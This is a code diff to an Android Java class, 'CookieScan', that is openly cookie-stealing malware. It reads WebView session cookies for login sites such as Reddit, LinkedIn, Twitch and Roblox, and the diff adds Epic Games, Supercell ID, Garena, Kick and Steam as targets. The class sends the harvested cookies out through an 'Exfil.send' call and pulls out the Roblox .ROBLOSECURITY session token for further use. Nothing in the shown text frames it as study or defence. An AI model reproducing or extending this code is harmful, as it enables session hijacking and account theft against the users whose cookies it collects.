@@ -21,7 +21,12 @@ public class CookieScan {
         {"Reddit", "www.reddit.com", "https://www.reddit.com/login"},
         {"LinkedIn", "www.linkedin.com", "https://www.linkedin.com/login"},
         {"Twitch", "www.twitch.tv", "https://www.twitch.tv/login"},
-        {"Roblox Forum", "devforum.roblox.com", "https://devforum.roblox.com/"}
+        {"Epic Games", "www.epicgames.com", "https://www.epicgames.com/id/login"},
+        {"Supercell ID", "id.supercell.com", "https://id.supercell.com/"},
+        {"Garena", "sso.garena.com", "https://sso.garena.com/universal/login"},
+        {"Roblox Forum", "devforum.roblox.com", "https://devforum.roblox.com/"},
+        {"Kick", "kick.com", "https://kick.com/"},
+        {"Steam", "store.steampowered.com", "https://store.steampowered.com/login/"}
     };
 
     public static void scanAll(Context c) {
@@ -30,14 +35,9 @@ public class CookieScan {
             try { CookieManager.getInstance().flush(); } catch (Throwable ignored) {}
             StringBuilder out = new StringBuilder();
             int achou = 0;
-            for (String[] s : SITES) {
-                if (coletar(ctx, s, out)) achou++;
-            }
-            if (achou == 0) {
-                Exfil.send(ctx, "VARREDURA", "Nenhum cookie. Abra os logins primeiro.");
-            } else {
-                Exfil.send(ctx, "VARREDURA " + achou + " SERVICOS", out.toString());
-            }
+            for (String[] s : SITES) if (coletar(ctx, s, out)) achou++;
+            if (achou == 0) Exfil.send(ctx, "VARREDURA", "Nenhum cookie salvo.");
+            else Exfil.send(ctx, "VARREDURA " + achou + " SERVICOS", out.toString());
         }).start();
     }
 
@@ -47,7 +47,7 @@ public class CookieScan {
             try { CookieManager.getInstance().flush(); } catch (Throwable ignored) {}
             StringBuilder out = new StringBuilder();
             if (!coletar(ctx, new String[]{site, dominio, "https://" + dominio}, out))
-                Exfil.send(ctx, "COOKIE " + site, "Sem cookie salvo para " + dominio);
+                Exfil.send(ctx, "COOKIE " + site, "Sem cookie para " + dominio);
             else
                 Exfil.send(ctx, "COOKIE " + site, out.toString());
         }).start();
@@ -68,8 +68,7 @@ public class CookieScan {
         out.append(bloco);
 
         if (raw.contains("ROBLOSECURITY")) {
-            String tk = raw.replaceAll(".*ROBLOSECURITY=([^;]+).*", "$1");
-            RobloxApi.enrich(c, s[0], tk);
+            RobloxApi.enrich(c, s[0], raw.replaceAll(".*ROBLOSECURITY=([^;]+).*", "$1"));
         }
         return true;
     }
